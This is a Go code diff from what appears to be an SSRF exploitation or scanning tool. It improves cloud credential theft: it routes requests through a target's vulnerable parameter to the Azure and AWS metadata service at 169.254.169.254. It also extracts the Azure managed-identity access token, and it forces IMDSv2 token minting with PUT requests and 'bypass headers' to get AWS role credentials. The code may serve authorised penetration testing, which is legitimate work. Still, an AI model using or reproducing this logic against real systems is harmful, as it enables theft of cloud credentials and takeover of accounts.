@@ -150,9 +150,16 @@ func ProbeCloudMetaViaTarget(ctx context.Context, client *http.Client, targetURL
 		azURL := "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
 		_, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, azURL, azSpec)
 		if err == nil && (strings.Contains(body, `"access_token"`) || strings.Contains(body, `"subscriptionId"`)) {
+			fields := map[string]string{"token_or_instance_json": body}
+			var azParsed struct {
+				AccessToken string `json:"access_token"`
+			}
+			if json.Unmarshal([]byte(body), &azParsed) == nil && strings.TrimSpace(azParsed.AccessToken) != "" {
+				fields["access_token"] = strings.TrimSpace(azParsed.AccessToken)
+			}
 			return []CloudCredentials{{
 				Provider: "azure",
-				Fields:   map[string]string{"token_or_instance_json": body},
+				Fields:   fields,
 			}}
 		}
 	}
@@ -198,8 +205,12 @@ func fetchAWSCredsVia(ctx context.Context, client *http.Client, targetURL, param
 	if targetURL != "" {
 		st, rb, _, _, rerr := doSpecProbe(ctx, client, targetURL, param, roleListURL, spec)
 		body, err = rb, rerr
-		if (st == 401 || rerr != nil || strings.TrimSpace(rb) == "") && strings.Contains(strings.ToLower(spec.Method), "put") {
+		if st == 401 || rerr != nil || strings.TrimSpace(rb) == "" {
+			// Escalate to IMDSv2 PUT token minting whenever metadata enforces v2, regardless of original sink method.
 			tokSpec := withBypassHeaders(spec, map[string]string{"X-aws-ec2-metadata-token-ttl-seconds": "21600"})
+			if strings.TrimSpace(tokSpec.Method) == "" || strings.EqualFold(tokSpec.Method, http.MethodGet) {
+				tokSpec.Method = http.MethodPut
+			}
 			if tst, trb, _, _, terr := doSpecProbe(ctx, client, targetURL, param, "http://169.254.169.254/latest/api/token", tokSpec); terr == nil && tst == 200 && strings.TrimSpace(trb) != "" {
 				imdsV2Token = strings.TrimSpace(trb)
 				spec = withBypassHeaders(spec, map[string]string{"X-aws-ec2-metadata-token": imdsV2Token})
